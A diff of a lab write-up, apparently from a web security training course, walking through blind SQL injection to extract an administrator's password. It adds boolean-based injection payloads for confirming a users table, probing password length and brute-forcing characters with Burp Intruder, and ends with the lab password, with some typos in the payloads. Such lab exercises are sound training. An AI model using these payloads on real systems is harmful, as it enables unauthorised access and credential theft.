@@ -10,5 +10,22 @@ To solve the lab, log in as the administrator user.
 
 ![proses](image/sql11p1.png)
 2.confirm that we have a users table
-'and (select 'x' from users LIMIT 1)='x' -- ,x is represent any value.
+'and (select 'x' from users LIMIT 1)='x' -- ,x is represent any value. users table is exists
 ![proses](image/sql11p2.png)
+
+3.confirm username administrator is exist: 'and (select username from users where username ='administrator')='administrator'--
+administrator user is exists
+![proses](image/sql11p3.png)
+
+4.enumerate the password of the administrator user
+'and (select users from users where username ='administrator' and LENGTH(passsword)>1)='administrator'--
+
+5.bruceforce the password characters
+'and (select substring(password,1,1) from users where username='administrator')='a'--
+Because  I use the Community Edition, it takes a bit longer to complete the brute force.
+![Bruce force](image/sql11bruce.png)
+Because when we use intruder it's take a long time so i use burp intruder
+![Burpforce](image/sql11i.png)
+the password is=ezngbh91sjxzyvz1pqll
+And Boom After take a long time finally we solve the lab
+![solved](image/sql11after.png)
